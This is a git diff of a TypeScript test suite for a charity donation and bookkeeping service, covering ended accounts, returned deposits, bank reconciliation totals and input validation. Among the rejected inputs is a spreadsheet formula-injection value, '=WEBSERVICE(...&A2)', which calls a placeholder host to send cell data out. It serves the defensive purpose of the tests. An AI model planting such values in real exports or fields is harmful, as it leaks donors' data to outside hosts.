@@ -747,9 +747,11 @@ describe('giving', () => {
       }
     }
 
-    // Somebody paid, no signed message has arrived, and then the charity's account is ended.
+    // Two people paid. A signed message came for one of them, and then the charity's account ends.
     const paid = await opened();
     await company.pay(paid.page, { quiet: true });
+    const known = await opened();
+    await pay(known.reference);
     const end = (at: Date | null) =>
       unguarded(
         `update finance.recipient set ended_at = $1 where mosque_id = $2 and result = 'approved'`,
@@ -758,6 +760,7 @@ describe('giving', () => {
     await end(h.now());
     try {
       expect(await codeOf(paid.again())).toEqual([409, 'maybe_paid']);
+      expect(await codeOf(known.again()), 'in the book').toEqual([409, 'gift_finished']);
     } finally {
       await end(null);
     }
@@ -786,6 +789,11 @@ describe('giving', () => {
       { lastName: 'Be\u0085' },
       { title: 'Mr\r' + 'x' },
       { house: '4242 4242 4242 4242' },
+      { house: '4242.4242.4242.4242' },
+      // A spreadsheet reads on to the next quotation mark, over the end of the row.
+      { house: '"=WEBSERVICE(""http://example.org/""&A2)"' },
+      { firstName: '"1' },
+      { lastName: '＝1+1' },
     ])
       expect(
         await codeOf(
@@ -1063,7 +1071,8 @@ describe('entries by people', () => {
       await c.query(
         `insert into finance.deposit_item (id, org_id, mosque_id, deposit_id, kind, pence, fee_pence, source) values
          ('txn_own', $1, $2, 'po_open', 'other_adjustment', -200, 0, 'item:txn_own'),
-         ('txn_refund', $1, $2, 'po_open', 'refund', -1000, 0, 'refund:re_1')`,
+         ('txn_refund', $1, $2, 'po_open', 'refund', -1000, 0, 'refund:re_1'),
+         ('txn_returned', $1, $2, 'po_open', 'payout_failure', 500, 0, 'deposit_failed:po_first')`,
         [orgId, mosqueId],
       );
     });
@@ -1075,10 +1084,11 @@ describe('entries by people', () => {
       purpose: 'Monthly fee of the payment company',
     });
     const deposits = await itemsOf('tre', '/deposits');
-    expect(deposits[0]).toMatchObject({ id: 'po_open', status: 'open', items: 2 });
+    expect(deposits[0]).toMatchObject({ id: 'po_open', status: 'open', items: 3 });
     expect(deposits[0]?.unknown).toMatchObject([
       { id: 'txn_own', pence: -200, needsPerson: true, prepared: false },
       { id: 'txn_refund', pence: -1000, needsPerson: false },
+      { id: 'txn_returned', pence: 500, needsPerson: false },
     ]);
     expect(deposits[1]).toMatchObject({ status: 'posted', unknown: [] });
     expect(await codeOf(post('tre', '/entries', item('txn_refund')))).toEqual([
@@ -1091,9 +1101,16 @@ describe('entries by people', () => {
       pence: 200,
       item: { id: 'txn_own', pence: -200, account: 'fees' },
     });
-    expect((await itemsOf('rev', '/deposits'))[0]?.unknown).toMatchObject([{ prepared: true }, {}]);
+    expect((await itemsOf('rev', '/deposits'))[0]?.unknown).toMatchObject([
+      { prepared: true },
+      {},
+      {},
+    ]);
     await approve('entry', entry.id);
-    expect((await itemsOf('rev', '/deposits'))[0]?.unknown).toMatchObject([{ id: 'txn_refund' }]);
+    expect((await itemsOf('rev', '/deposits'))[0]?.unknown).toMatchObject([
+      { id: 'txn_refund' },
+      { id: 'txn_returned' },
+    ]);
     expect(await codeOf(post('tre', '/entries', item('txn_own')))).toEqual([409, 'item_explained']);
     const { json } = await get('rev', '/deposits?limit=1');
     const next = await itemsOf('rev', `/deposits?limit=1&cursor=${String(json.nextCursor)}`);
@@ -1108,8 +1125,22 @@ describe('entries by people', () => {
     await goTo(new Date(START.getTime() + 3 * DAY + 1));
     expect((await itemsOf('tre', '/deposits'))[0]?.unknown).toMatchObject([
       { id: 'txn_refund', needsPerson: true },
+      { id: 'txn_returned', needsPerson: true },
     ]);
     expect(await made('tre', '/entries', item('txn_refund'))).toMatchObject({ pence: 1000 });
+    // The deposit that came back is still open itself, so its own entry has to come first.
+    await atSite(h.t.admin, 'a1', (c) =>
+      c.query(
+        `insert into finance.deposit (id, org_id, mosque_id, pence, arrives_on, seen_at) values ('po_first', $1, $2, 500, '2027-07-05', $3)`,
+        [orgId, mosqueId, START],
+      ),
+    );
+    const now = (await itemsOf('tre', '/deposits')).find((d) => d.id === 'po_open');
+    expect(now?.unknown).toMatchObject([{}, { id: 'txn_returned', needsPerson: false }]);
+    const refused = await post('tre', '/entries', item('txn_returned'));
+    expect([refused.status, refused.json.code]).toEqual([409, 'item_will_come']);
+    expect(refused.json.detail).toMatch(/explain what is still open in that deposit/i);
+    await unguarded(`delete from finance.deposit where id = $1`, ['po_first']);
     await goTo(START);
   });
 
@@ -1278,7 +1309,13 @@ describe('a bank statement', () => {
       expect((await explain('tre', e.journalId)).status).toBe(200);
     expect(await codeOf(explain('rev', waiting[0]?.journalId))).toEqual([403, 'forbidden']);
     expect(await codeOf(explain('tre', IDS.a1))).toEqual([404, 'not_found']);
-    for (const nothing of ['xxx', '...', '12 34'])
+    for (const nothing of [
+      'xxx',
+      '...',
+      '12 34',
+      '\u200b\u200b \u200b\u200b',
+      '\u2060\u2060 \u2060\u2060',
+    ])
       expect(await codeOf(explain('tre', waiting[0]?.journalId, nothing)), nothing).toEqual([
         400,
         'invalid_request',
@@ -1297,8 +1334,11 @@ describe('a bank statement', () => {
     expect(explained).toEqual({
       lines: 0,
       linesPence: 0,
+      linesOutPence: 0,
       entries: waiting.length,
       entriesPence: waiting.reduce((sum, w) => sum + Number(w.pence), 0),
+      // Apart, because £5,000 in and £5,000 out would look like nothing.
+      entriesOutPence: waiting.reduce((sum, w) => sum + Math.max(0, -Number(w.pence)), 0),
     });
     const lastDay = `account = 'bank' and journal_id in (select id from finance.journal where booked_on <= $1)`;
     const { rows } = await h.t.admin.query<{ n: string }>(
